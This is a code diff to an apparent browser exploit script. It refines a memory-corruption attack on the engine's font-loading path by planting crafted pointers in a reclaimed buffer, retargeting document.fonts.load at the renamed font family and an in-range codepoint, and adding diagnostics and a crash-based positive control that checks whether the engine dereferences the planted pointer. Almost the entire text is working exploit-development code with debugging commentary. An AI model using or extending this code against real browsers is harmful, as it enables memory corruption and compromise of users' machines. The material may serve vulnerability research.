@@ -717,6 +717,7 @@ function phase3(){
                     without any vtable check (Finding 13 deref, now [M]).
                     DEATH  = something on the append path touches it. */
         if(qint('mw',0)===1){
+          var famL=window.__F1.fam;                /* the lane face's family (renamed in F1) */
           var dmmObj=hit.A-0x10n;                 /* DOMMatrix object start */
           var lane=bufsL[0][0];                    /* the reclaim lane */
           var selfA=selfL;                         /* lane address */
@@ -731,7 +732,7 @@ function phase3(){
           try{document.fonts.add(faces[window.__F1.zi]);loaded=true;}catch(e){bs('F3-MW-ADD-ERR');}
           bs('F3-MW-ADD-'+loaded);
           bs('F3-MW-GO');
-          try{document.fonts.load('1em vf, v1','AB');}catch(e){bs('F3-MW-LOAD-THREW');}
+          try{document.fonts.load('1em '+famL,String.fromCodePoint(0x1800));}catch(e){bs('F3-MW-LOAD-THREW');}
           bs('F3-MW-AFTER-LOAD');                   /* reaching here = alive past wrapper() */
           /* What did the engine DO with our pointer? The lane IS the read
              vehicle, so snapshot it (JS copy) BEFORE any qA/restore, then
@@ -749,8 +750,54 @@ function phase3(){
              does a SECOND fonts.load() take the same path? */
           for(var z2=0xA0;z2<0xB8;z2++)lane[z2]=0;lane[0xA0]=1;put64(lane,0xA8,dmmObj);put64(lane,0x78,selfA+0xA0n);
           bs('F3-MW-REPLANTED');
-          try{document.fonts.load('1em vf, v1','AB');}catch(e){bs('F3-MW-LOAD2-THREW');}
+          try{document.fonts.load('1em '+famL,String.fromCodePoint(0x1800));}catch(e){bs('F3-MW-LOAD2-THREW');}
           bs('F3-MW-AFTER-LOAD2');
+          /* ==== DIAG: is the lane face REACHABLE by the lookup at all? ====
+             The engine's own oracle: fonts.check('1em '+fam, cp) returns false
+             iff a face with that family covers cp (the F1 oracle relies on
+             this). Probe a few cp values; also probe the JS wrapper's view:
+             face.family, face.status, document.fonts.size, fonts.has(face). */
+          try{
+            var famNow=faces[window.__F1.zi].family;
+            var stNow=faces[window.__F1.zi].status;
+            var hasIt=false;try{hasIt=document.fonts.has(faces[window.__F1.zi]);}catch(e){}
+            var sz=-1;try{sz=document.fonts.size;}catch(e){}
+            var chk='';var cps=[0x41,0x1000,0x1800,0x2000,0x2001];
+            for(var ci=0;ci<cps.length;ci++){var r=null;try{r=document.fonts.check('1em '+famL,String.fromCodePoint(cps[ci]));}catch(e){r='X';}chk+=cps[ci].toString(16)+'='+(r===false?'F':(r===true?'T':'X'))+' ';}
+            bs('F3-MW-DIAG-family='+famNow+',status='+stNow+',has='+hasIt+',size='+sz+',famL='+famL+',check='+chk);
+          }catch(e){bs('F3-MW-DIAG-ERR');}
+          /* Stronger: does fonts.load(fam) RESOLVE with faces (match happened
+             => wrapper() called on each) or with [] (no match)? Async — but
+             the result arrives before the 1s ALIVE timer in prior loads. */
+          try{
+            document.fonts.load('1em '+famL,String.fromCodePoint(0x1800)).then(
+              function(fs){bs('F3-MW-LOAD-RESOLVED-n='+(fs?fs.length:-1)+(fs&&fs.length?'-fam0='+fs[0].family+',st0='+fs[0].status:''));},
+              function(e){bs('F3-MW-LOAD-REJECTED-'+String(e&&e.name));}
+            );
+          }catch(e){bs('F3-MW-LOAD-PROMISE-ERR');}
+          /* ==== POSITIVE CONTROL: did the engine READ m_ptr at all? ====
+             rc unchanged (POST-DMM rc=1) is ambiguous: either the Ref did
+             not count, or wrapper() was never reached on THIS face. Point
+             m_ptr at an unmapped VA (0x400000000000): if the engine derefs
+             it -> crash = proof the path is taken. Survive = the path was
+             not reached (need the right face). Run after the 2 live passes
+             so both results land in the same load. */
+          for(var z3=0xA0;z3<0xB8;z3++)lane[z3]=0;lane[0xA0]=1;
+          for(var z3=0xA0;z3<0xB8;z3++)lane[z3]=0;lane[0xA0]=1;
+          put64(lane,0xA8,0x400000000000n);put64(lane,0x78,selfA+0xA0n);
+          /* 01:10 lesson: fonts.load('1em vf, v1') does NOT match the lane
+             face — its family was renamed to fam (zz0/zz1) in F1. Load the
+             family the lane face ACTUALLY answers to. */
+          var famL=window.__F1.fam;
+          /* 01:13 lesson: matchingFacesExcludingPreinstalledFonts(family, TEXT)
+             filters by unicode-range too. After restoreBufs the lane range is
+             the snap2 one (0x1000..0x2000) — 'A' (0x41) is OUTSIDE it, so the
+             face never enters matchingFaces and wrapper() is never called.
+             Use a codepoint INSIDE the restored range. */
+          var inRange=String.fromCodePoint(0x1800);
+          bs('F3-MW-POISON-PLANTED-m_ptr=0x400000000000-fam='+famL+'-text=U+1800');
+          try{document.fonts.load('1em '+famL,inRange);}catch(e){bs('F3-MW-POISON-THREW');}
+          bs('F3-MW-POISON-AFTER-LOAD');        /* reaching here = m_ptr NOT dereferenced */
           setTimeout(function(){bs('F3-MW-ALIVE-1s');},1000);
         }
       }
